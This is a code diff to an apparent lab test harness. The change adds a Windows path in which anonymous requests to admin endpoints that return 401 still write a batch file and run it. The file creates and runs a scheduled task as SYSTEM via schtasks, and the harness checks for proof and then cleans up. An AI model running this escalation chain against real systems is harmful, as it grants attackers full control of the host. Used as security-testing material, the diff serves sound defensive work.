@@ -71,6 +71,7 @@ def main():
     ap.add_argument("--forger-dll", required=True)
     ap.add_argument("--sudo-app", action="store_true")
     ap.add_argument("--root-consumers", action="store_true")
+    ap.add_argument("--windows-system", action="store_true")
     ap.add_argument("--labuser", default="eopr3lab")
     ap.add_argument("--dotnet", default=shutil.which("dotnet") or "dotnet")
     ap.add_argument("--python", default=sys.executable)
@@ -379,6 +380,35 @@ def main():
                 counts["sshd_root_login_uid0"] += r.returncode == 0 and r.stdout.strip() == "0"
             sudo(["sh", "-c", "test -f /tmp/eop-r3-sshd.pid && kill $(cat /tmp/eop-r3-sshd.pid) 2>/dev/null || true; rm -f /root/.ssh/authorized_keys /tmp/eop-r3-sshd.pid"])
 
+        # ---- R3: Windows stock Task Scheduler -> SYSTEM from an anonymous denied handler ----
+        if a.windows_system and os.name == "nt":
+            anon = Client(base)
+            proof = os.path.join(a.workdir, "system-proof.txt")
+            batch = os.path.join(a.workdir, "eop-r3-system-task.cmd")
+            content = ("@echo off\r\n"
+                       f'schtasks /create /tn EopR3System /tr "cmd /c whoami > {proof}" /sc once /st 00:00 /ru SYSTEM /f\r\n'
+                       "schtasks /run /tn EopR3System\r\n")
+            s, b = anon.req("POST", "/admin/syswrite", {"path": batch, "content": content}); wb = jbody(b)
+            counts["win_system_syswrite_status_401"] += s == 401
+            counts["win_system_syswrite_wrote"] += s == 401 and wb.get("wrote") is True
+            s, b = anon.req("POST", "/admin/jobs", {"cmd": '"' + batch + '"'}); jb2 = jbody(b)
+            counts["win_system_job_status_401"] += s == 401
+            counts["win_system_job_ran"] += s == 401 and jb2.get("ran") is True
+            counts["win_system_task_created"] += s == 401 and ("SUCCESS" in (jb2.get("stdout") or "")) and ("EopR3System" in (jb2.get("stdout") or "") or "EopR3System" in (jb2.get("stderr") or ""))
+            ok = False
+            for _ in range(40):
+                try:
+                    txt = open(proof, encoding="utf-8", errors="replace").read().strip().lower()
+                    if "nt authority\\system" in txt or txt.endswith("\\system"):
+                        ok = True; break
+                except Exception:
+                    pass
+                time.sleep(0.5)
+            counts["win_system_proof_task_scheduler"] += ok
+            anon.req("POST", "/admin/jobs", {"cmd": "schtasks /delete /tn EopR3System /f"})
+            for f in (batch, proof):
+                try: os.remove(f)
+                except Exception: pass
         # ---- persistence across SIGKILL + restart ----
         pid_before = meta1.get("processId")
         if a.sudo_app:
